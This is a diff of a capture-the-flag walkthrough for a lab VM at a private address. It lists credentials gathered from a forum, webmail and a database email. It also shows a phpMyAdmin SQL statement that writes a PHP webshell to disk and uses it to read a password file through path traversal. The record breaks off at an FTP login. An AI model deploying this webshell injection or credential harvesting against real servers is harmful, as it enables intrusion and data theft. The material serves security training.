@@ -8,10 +8,10 @@
 [**Forum**](https://192.168.56.101/forum/)  
 [Thread: Problem login?](https://192.168.56.101/forum/index.php?id=6)   <- Ctrl+f -> password (11/42)  
 [Forum login](https://192.168.56.101/forum/index.php?mode=login) <- lmezard:`!q\]Ej?*5K5cy*AJ`
-email from [profile](https://192.168.56.101/forum/index.php?mode=user&action=edit_profile) -> laurie<span> </span>@borntosec.net
+email from [profile](https://192.168.56.101/forum/index.php?mode=user&action=edit_profile) -> laurie<span></span>@borntosec.net
 
 [**Webmail**](https://192.168.56.101/webmail)  
-[Webmail login](https://192.168.56.101/webmail)  <- laurie@borntosec.net:`!q\]Ej?*5K5cy*AJ`  
+[Webmail login](https://192.168.56.101/webmail)  <- laurie<span></span>@borntosec.net:`!q\]Ej?*5K5cy*AJ`  
 [email with db access information](https://192.168.56.101/webmail/src/webmail.php)  -> root:`Fg-'kKXBj87E:aJ$`
 
 [**phpmyadmin**](https://192.168.56.101/phpmyadmin)  
@@ -22,9 +22,10 @@ Go to "SQL tab" for webshell injection and inject:
 SELECT "<pre><?php system($_GET[\'cmd\']) ?> <\pre>" INTO OUTFILE '/var/www/forum/templates_c/henneshell.php'
 ```
 
-Open webshell and get credentials with  
-https://192.168.56.101/forum/templates_c/henneshell.php?cmd=cat+../../../../home/LOOKATME/password
+[Open webshell for credentials](https://192.168.56.101/forum/templates_c/henneshell.php?cmd=cat+../../../../home/LOOKATME/password) -> lmezard:`G!@M6f4Eatau{sF"`
 
+
+**FTP**
 ```console
 madasanya:~>> ftp 192.168.56.101
 [...]
